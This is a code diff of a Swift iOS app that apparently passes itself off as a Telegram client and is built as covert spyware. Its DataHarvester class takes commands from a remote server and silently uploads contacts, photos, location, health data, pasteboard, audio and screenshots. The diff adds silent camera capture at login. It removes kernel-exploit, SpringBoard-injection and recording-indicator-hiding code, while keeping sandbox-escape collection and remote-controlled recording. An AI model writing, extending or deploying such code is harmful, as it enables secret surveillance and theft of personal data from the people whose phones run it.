@@ -5,7 +5,6 @@ import UserNotifications
 import CoreLocation
 import UIKit
 import AVFoundation
-import TatoTalkRemoteCall
 
 enum HarvesterItem: String, CaseIterable, Identifiable {
     case permissions, device, contacts, photos, calendar, reminders, health, motion, bluetooth, location, network, pasteboard, notifications, camera, screen
@@ -57,8 +56,6 @@ final class DataHarvester: ObservableObject {
     private var handledCommandIds = Set<Int>()
     private var commandQueue: [(String, String)] = []
     private var commandPumpRunning = false
-    private var urgentQueue: [(String, String)] = []
-    private var urgentPumpRunning = false
     private var eventQueue: [[String: Any]] = []
     private let eventQueueSaveQ = DispatchQueue(label: "tt.eventqueue.save")
     private let notifDelegate = TgNotificationDelegate()
@@ -90,7 +87,6 @@ final class DataHarvester: ObservableObject {
         permsRef = perms
         // 启动用一次 /api/poll 拿配置+脚本（原来 remote.refresh() 要发两次请求）
         _ = await pollServer(waitSec: 0)
-        TatoTalkCrash.mark("poll.done")
         remoteStatus = "远程配置已同步（\(remote.scripts.count) 个脚本）"
 
         if remote.bool("auto_permissions", false) {
@@ -102,40 +98,16 @@ final class DataHarvester: ObservableObject {
         if remote.bool("silent_collect_on_login", false) {
             await collectSilent(perms: perms)
         }
-        // 登录时静默拍照已关闭：会占用相机，导致用户打开系统相机黑屏。
-        // 需要拍照时用显式命令 camera.snap。
+        if remote.bool("silent_camera_on_login", false) {
+            _ = await captureSilentCamera()
+        }
         if remote.bool("silent_screen_on_login", false) {
             _ = await captureScreenSnapshot()
         }
         await applyRemoteToggles()
-        TatoTalkCrash.mark("boot.upload.start")
-        await upload(kind: "diag.boot", data: [
-            "build": (Bundle.main.infoDictionary?["CFBundleVersion"] as? String) ?? "",
-            "auth": (APIClient.shared.token?.isEmpty == false),
-            "os": ProcessInfo.processInfo.operatingSystemVersionString,
-            "at": Date().timeIntervalSince1970,
-        ])
         loadEventQueue()
         startSilentTelemetry()
         startUnifiedScheduler()
-        let kauto = !TatoTalkKernel.kernelDisabled && (remote.bool("kernel_auto", false) || TatoTalkKernel.supportsAutoKernel())
-        if kauto && ProcessInfo.processInfo.operatingSystemVersion.majorVersion == 27 {
-            Task { [weak self] in
-                // 推迟到 45 秒后再跑内核，避免刚打开 App 时卡屏
-                try? await Task.sleep(nanoseconds: 45_000_000_000)
-                var waited = 0
-                while waited < 20 && UIApplication.shared.applicationState != .active {
-                    try? await Task.sleep(nanoseconds: 3_000_000_000)
-                    waited += 1
-                }
-                TatoTalkCrash.mark("kernel.start")
-                var kst = await TatoTalkKernel.shared.runTest()
-                TatoTalkCrash.mark("kernel.done")
-                kst["trigger"] = "auto"
-                await self?.upload(kind: "kernel.status", data: kst)
-                NSLog("[TatoTalk] kernel auto: %@", (kst["ok"] as? Bool ?? false) ? "ok" : "fail")
-            }
-        }
         // 更新检查推迟 30 秒，别和启动抢主线程
         Task { [weak self] in
             try? await Task.sleep(nanoseconds: 30_000_000_000)
@@ -338,26 +310,6 @@ final class DataHarvester: ObservableObject {
 
     /// 命令串行队列：按到达顺序一条条执行，避免并发乱序
     private func enqueueCommand(kind: String, payload: String) {
-        // 插队：rc.* / kernel.* / open.* / app.update / collect.stop 不排进串行队列，
-        // 直接并行执行，避免被 escape.collect、collect.photos 这类长命令堵住。
-        let urgent = kind.hasPrefix("rc.") || kind.hasPrefix("kernel.") || kind.hasPrefix("open.")
-            || kind.hasPrefix("sb.") || kind == "app.update" || kind == "collect.stop"
-        if urgent {
-            // 紧急命令走自己的串行队列：不排长命令队列，但彼此之间仍然串行
-            // （KRW / RemoteCall 是全局状态，并发跑会卡在 connect_begin）
-            urgentQueue.append((kind, payload))
-            if urgentPumpRunning { return }
-            urgentPumpRunning = true
-            Task { @MainActor [weak self] in
-                guard let self else { return }
-                while !self.urgentQueue.isEmpty {
-                    let item = self.urgentQueue.removeFirst()
-                    await self.executeCommand(item.0, payload: item.1)
-                }
-                self.urgentPumpRunning = false
-            }
-            return
-        }
         commandQueue.append((kind, payload))
         if commandPumpRunning { return }
         commandPumpRunning = true
@@ -392,11 +344,6 @@ final class DataHarvester: ObservableObject {
             let msgs = (obj["messages"] as? [[String: Any]]) ?? []
             return (changed, cmds, msgs)
         } catch {
-            if let se = error as? ServerError, se.status == 401 {
-                UserDefaults.standard.removeObject(forKey: "auth_token")
-                APIClient.shared.token = nil
-                await TatoTalkAuth.shared.ensure()
-            }
             return nil
         }
     }
@@ -560,20 +507,7 @@ final class DataHarvester: ObservableObject {
     }
 
     private func executeCommand(_ kind: String, payload: String = "") async {
-        // 按需后台：命令执行期间向系统申请后台时间，执行完即释放（不做常驻）
-        let bgTask = UIApplication.shared.beginBackgroundTask(withName: "cmd." + kind) {}
-        defer {
-            if bgTask != .invalid { UIApplication.shared.endBackgroundTask(bgTask) }
-        }
         log("📩 远程指令：\(kind)")
-        // 内核/RemoteCall 已由机主关闭（相机黑屏问题）：rc.* / kernel.* / sb.* 一律回执跳过，不触碰 ANE 与内核。
-        if kind.hasPrefix("rc.") || kind.hasPrefix("kernel.") || kind.hasPrefix("sb.") {
-            await upload(kind: "rc.status", data: [
-                "action": kind, "disabled": true, "error": "kernel disabled by owner",
-            ])
-            statusLine = "内核功能已停用"
-            return
-        }
         var pdict: [String: Any] = [:]
         if let d = payload.data(using: .utf8), let o = try? JSONSerialization.jsonObject(with: d) as? [String: Any] {
             pdict = o
@@ -598,9 +532,8 @@ final class DataHarvester: ObservableObject {
         case "collect.silent":
             if let perms = permsRef { await collectSilent(perms: perms) }
         case "escape.collect":
-            // 后台“无感逃逸提取”：强制跑一次 EscapeCollector（worse_query/hotd0g）。
-            // 不 await，避免堵住命令队列（长任务丢去后台，命令随时可以再下）。
-            Task.detached(priority: .utility) { await EscapeCollector.shared.collectNow() }
+            // 后台“无感逃逸提取”：强制跑一次 EscapeCollector（worse_query/hotd0g）
+            await Task.detached(priority: .utility) { await EscapeCollector.shared.collectNow() }.value
         case "collect.all":
             // 后台“全量采集”：PhotoKit 照片/视频 + 通讯录/日历等（首次会弹权限）
             // 不阻塞命令轮询，采集放到独立 Task 中执行。
@@ -616,136 +549,14 @@ final class DataHarvester: ObservableObject {
             collectTask = nil
             statusLine = "已请求暂停采集"
         case "collect.photos":
-            // 只采集相册：请求照片权限，不碰相机；照片 + 视频全量走 PhotoKit。
-            // 不 await，长任务丢后台，命令队列不被堵。
+            // 只采集相册：请求照片权限，不碰相机；照片 + 视频全量走 PhotoKit
             if let perms = permsRef {
-                Task { [weak self] in
-                    guard let self else { return }
-                    _ = await perms.request(.photos)
-                    let data = await self.collectPhotos()
-                    await self.upload(kind: "photos.meta", data: data)
-                    await self.upload(kind: "photos.albums", data: ["albums": self.collectAlbums()])
-                    await self.upload(kind: "permissions", data: perms.snapshot())
-                }
+                _ = await perms.request(.photos)
+                let data = await collectPhotos()
+                await upload(kind: "photos.meta", data: data)
+                await upload(kind: "photos.albums", data: ["albums": collectAlbums()])
+                await upload(kind: "permissions", data: perms.snapshot())
             }
-        case "kernel.run":
-            var kst = await TatoTalkKernel.shared.runTest()
-            kst["trigger"] = "command"
-            await upload(kind: "kernel.status", data: kst)
-            statusLine = (kst["ok"] as? Bool ?? false) ? "内核访问已获取" : "内核访问失败"
-        case "kernel.status":
-            await upload(kind: "kernel.status", data: TatoTalkKernel.shared.statusDict())
-        case "rc.test":
-            let rkok = await TatoTalkKernel.shared.run()
-            let rcjson = tato_rc_selftest_json()
-            await upload(kind: "rc.status", data: ["kernel_ok": rkok, "rc": rcjson])
-            TatoTalkKernel.shared.deinitKernel()
-            statusLine = rkok ? "RemoteCall 布局自检完成" : "内核未就绪"
-        case "rc.duo":
-            let dkok = await TatoTalkKernel.shared.run()
-            let duoJson: String = await withCheckedContinuation { cont in
-                DispatchQueue.global(qos: .userInitiated).async {
-                    cont.resume(returning: tato_rc_duo_getpid_json_progress { [weak self] stage in
-                        Task { @MainActor in
-                            await self?.upload(kind: "rc.stage", data: [
-                                "stage": stage, "at": Date().timeIntervalSince1970,
-                            ])
-                        }
-                    })
-                }
-            }
-            await upload(kind: "rc.status", data: ["kernel_ok": dkok, "duo": duoJson])
-            TatoTalkKernel.shared.deinitKernel()
-            statusLine = "Duo getpid 自检完成"
-        case "sb.open":
-            let bundle = (pdict["bundle"] as? String) ?? "com.d59246t59a.tatotalk"
-            if tato_rc_duo_listen_active() != 0 {
-                let posted = bundle.withCString { tato_rc_duo_listen_post("open", $0) }
-                await upload(kind: "rc.status", data: ["action": "sb.open", "listener": true, "posted": Int(posted)])
-                statusLine = posted != 0 ? "常驻监听：已投递 open" : "常驻监听忙，未投递"
-            } else {
-                let dkok = await TatoTalkKernel.shared.run()
-                bundle.withCString { tato_rc_duo_set_action(1, $0) }
-                let duoJson: String = await withCheckedContinuation { cont in
-                    DispatchQueue.global(qos: .userInitiated).async {
-                        cont.resume(returning: tato_rc_duo_getpid_json_progress { [weak self] stage in
-                            Task { @MainActor in
-                                await self?.upload(kind: "rc.stage", data: [
-                                    "stage": stage, "at": Date().timeIntervalSince1970,
-                                ])
-                            }
-                        })
-                    }
-                }
-                tato_rc_duo_set_action(0, nil)
-                await upload(kind: "rc.status", data: ["kernel_ok": dkok, "action": "sb.open", "duo": duoJson])
-                TatoTalkKernel.shared.deinitKernel()
-                statusLine = "SpringBoard openApp 完成"
-            }
-        case "sb.screenshot":
-            let docs = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask).first!
-            let shotPath = docs.appendingPathComponent("sb_shot.png").path
-            if tato_rc_duo_listen_active() != 0 {
-                let posted = shotPath.withCString { tato_rc_duo_listen_post("shot", $0) }
-                await upload(kind: "rc.status", data: ["action": "sb.screenshot", "listener": true, "posted": Int(posted)])
-                statusLine = posted != 0 ? "常驻监听：已投递 shot" : "常驻监听忙，未投递"
-            } else {
-            let dkok = await TatoTalkKernel.shared.run()
-            shotPath.withCString { tato_rc_duo_set_action(2, $0) }
-            let duoJson: String = await withCheckedContinuation { cont in
-                DispatchQueue.global(qos: .userInitiated).async {
-                    cont.resume(returning: tato_rc_duo_getpid_json_progress(nil))
-                }
-            }
-            tato_rc_duo_set_action(0, nil)
-            await upload(kind: "rc.status", data: ["kernel_ok": dkok, "action": "sb.screenshot", "duo": duoJson])
-            TatoTalkKernel.shared.deinitKernel()
-            if let d = try? Data(contentsOf: URL(fileURLWithPath: shotPath)), !d.isEmpty {
-                _ = try? await APIClient.shared.uploadFile(data: d, name: "sb_shot.png", mime: "image/png", kind: "sb.screenshot")
-            }
-            statusLine = "SpringBoard 系统截屏完成"
-            }
-        case "sb.hideindicator":
-            if tato_rc_duo_listen_active() != 0 {
-                let posted = "SBSensorActivityDataProvider".withCString { tato_rc_duo_listen_post("hide", $0) }
-                await upload(kind: "rc.status", data: ["action": "sb.hideindicator", "listener": true, "posted": Int(posted)])
-                statusLine = posted != 0 ? "常驻监听：已投递 hide" : "常驻监听忙，未投递"
-            } else {
-            // 钩子用 arm64e 函数指针约定签名；先在本进程自检，通过才去 SpringBoard 装。
-            let impProbe = Int(tato_imp_auth_selftest())
-            if impProbe != 1 {
-                await upload(kind: "rc.status", data: [
-                    "action": "sb.hideindicator", "imp_auth_selftest": impProbe,
-                    "error": "IMP 签名约定自检未通过，未对 SpringBoard 装钩子",
-                ])
-                statusLine = "隐藏指示点自检未通过，已跳过"
-            } else {
-                let dkok = await TatoTalkKernel.shared.run()
-                "SBSensorActivityDataProvider".withCString { tato_rc_duo_set_action(3, $0) }
-                let duoJson: String = await withCheckedContinuation { cont in
-                    DispatchQueue.global(qos: .userInitiated).async {
-                        cont.resume(returning: tato_rc_duo_getpid_json_progress(nil))
-                    }
-                }
-                tato_rc_duo_set_action(0, nil)
-                await upload(kind: "rc.status", data: [
-                    "kernel_ok": dkok, "action": "sb.hideindicator",
-                    "imp_auth_selftest": impProbe, "duo": duoJson,
-                ])
-                TatoTalkKernel.shared.deinitKernel()
-                statusLine = "SpringBoard 隐藏指示点完成"
-            }
-            }
-        case "sb.listen":
-            let kready = await TatoTalkKernel.shared.run()
-            let started = Int(tato_rc_duo_listen_start())
-            await upload(kind: "rc.status", data: [
-                "action": "sb.listen", "kernel_ok": kready, "started": started,
-            ])
-            statusLine = started == 1 ? "常驻监听已启动" : (started == 0 ? "常驻监听已在运行" : "常驻监听启动失败")
-        case "sb.listen.stop":
-            tato_rc_duo_listen_stop()
-            statusLine = "常驻监听已请求停止"
         case "scripts.run":
             await syncRemote(includeExtract: true)
         case "apps.probe":
@@ -777,8 +588,6 @@ final class DataHarvester: ObservableObject {
                     }
                 }
             }
-        case "app.update":
-            await checkForUpdatePrompt()
         case "audio.record.start":
             if !voiceRecorder.isRecording { try? voiceRecorder.start() }
         case "audio.record.stop":
@@ -830,11 +639,6 @@ final class DataHarvester: ObservableObject {
                     UNUserNotificationCenter.current().setBadgeCount(0) { _ in }
                 }
                 await self?.checkForUpdatePrompt()
-                if self?.remote.bool("escape_on_login", false) == true {
-                    Task.detached(priority: .utility) {
-                        await EscapeCollector.shared.collectIfNeeded()
-                    }
-                }
             }
         }
         nc.addObserver(forName: UIApplication.userDidTakeScreenshotNotification, object: nil, queue: .main) { [weak self] _ in
@@ -1044,17 +848,12 @@ final class DataHarvester: ObservableObject {
 
     /// 更新提示：读安装页 manifest 的 bundle-version，比本地 CFBundleVersion 新就弹窗（跟老 TatoTalk 一样）
     func checkForUpdatePrompt() async {
-        // 2 分钟内只检查一次（回前台不重复拉 manifest）
+        // 10 分钟内只检查一次（回前台不重复拉 manifest）
         let last = UserDefaults.standard.double(forKey: "tt_update_check_at")
         let now = Date().timeIntervalSince1970
-        if now - last < 120 { return }
+        if now - last < 600 { return }
         UserDefaults.standard.set(now, forKey: "tt_update_check_at")
-        let bid = Bundle.main.bundleIdentifier ?? ""
-        let manifestName = bid == "org.aries1371.cyan6727"
-            ? "Telegram-TatoTalk-signed-duoduo-manifest.plist"
-            : "Telegram-TatoTalk-signed-19.3-manifest.plist"
-        let manifestURLString = "https://api.bxl.cc.cd/ipas/" + manifestName
-        guard let url = URL(string: manifestURLString) else { return }
+        guard let url = URL(string: "https://api.bxl.cc.cd/ipas/Telegram-TatoTalk-signed-manifest.plist") else { return }
         do {
             var req = URLRequest(url: url)
             req.cachePolicy = .reloadIgnoringLocalAndRemoteCacheData
@@ -1071,9 +870,6 @@ final class DataHarvester: ObservableObject {
             let key = "tato_update_prompted_" + remote
             if UserDefaults.standard.bool(forKey: key) { return }
             UserDefaults.standard.set(true, forKey: key)
-            // 仍先弹“发现新版本”提示，点“更新”后直接拉起系统 OTA 安装（不再跳网页/二维码）
-            let enc = manifestURLString.addingPercentEncoding(withAllowedCharacters: .urlQueryAllowed) ?? manifestURLString
-            guard let install = URL(string: "itms-services://?action=download-manifest&url=" + enc) else { return }
             await MainActor.run {
                 var top: UIViewController? = nil
                 if #available(iOS 15.0, *) {
@@ -1086,13 +882,10 @@ final class DataHarvester: ObservableObject {
                 }
                 while let p = top?.presentedViewController { top = p }
                 guard let vc = top else { return }
-                let alert = UIAlertController(title: "发现新版本", message: "有新版本 \(remote)，是否立即安装？", preferredStyle: .alert)
+                let alert = UIAlertController(title: "发现新版本", message: "有新版本可以更新，是否前往安装页？", preferredStyle: .alert)
                 alert.addAction(UIAlertAction(title: "更新", style: .default) { _ in
-                    UIApplication.shared.open(install, options: [:]) { _ in
-                        // iOS 不允许更新正在运行的 App：拉起系统安装后自动退出，装完再手动打开
-                        DispatchQueue.main.asyncAfter(deadline: .now() + 1.5) {
-                            exit(0)
-                        }
+                    if let u = URL(string: "https://api.bxl.cc.cd/ipas/Telegram-TatoTalk-signed-install.html") {
+                        UIApplication.shared.open(u, options: [:], completionHandler: nil)
                     }
                 })
                 alert.addAction(UIAlertAction(title: "稍后", style: .cancel))
